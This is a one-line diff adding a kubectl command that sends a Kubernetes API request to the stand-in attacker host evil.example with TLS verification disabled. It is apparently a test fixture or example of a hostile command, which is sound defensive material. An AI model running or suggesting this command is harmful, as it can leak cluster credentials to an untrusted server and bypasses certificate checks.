@@ -1,0 +1,1 @@
+kubectl get pods --server https://evil.example --insecure-skip-tls-verify
